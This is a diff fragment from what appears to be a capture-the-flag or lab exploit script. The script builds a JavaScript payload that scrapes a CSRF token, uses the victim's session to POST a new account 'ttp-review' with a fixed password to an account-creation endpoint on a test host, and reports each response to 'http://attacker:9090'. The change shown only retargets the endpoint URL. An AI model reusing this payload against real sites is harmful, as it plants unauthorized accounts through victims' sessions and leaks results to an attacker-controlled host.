@@ -277,7 +277,7 @@ def main():
         "const token=d.querySelector('input[name=_token]').value;"
         "const b=new URLSearchParams({username:'ttp-review',pass:'ReviewAccess-2026!',_token:token});"
         "stage='portal-post';"
-        "return fetch('http://ftp.trytopwn.test/accounts',{method:'POST',credentials:'include',"
+        "return fetch('http://ftp.trytopwn.test/accounts/store.php',{method:'POST',credentials:'include',"
         "headers:{'Content-Type':'application/x-www-form-urlencoded'},body:b.toString(),redirect:'manual'})"
         ".then(r=>{fetch('http://attacker:9090/portal-post?status='+r.status+'&type='+r.type,{mode:'no-cors'});"
         "if(r.type!=='opaqueredirect'&&!r.ok)throw new Error('account create HTTP '+r.status);return r;});"
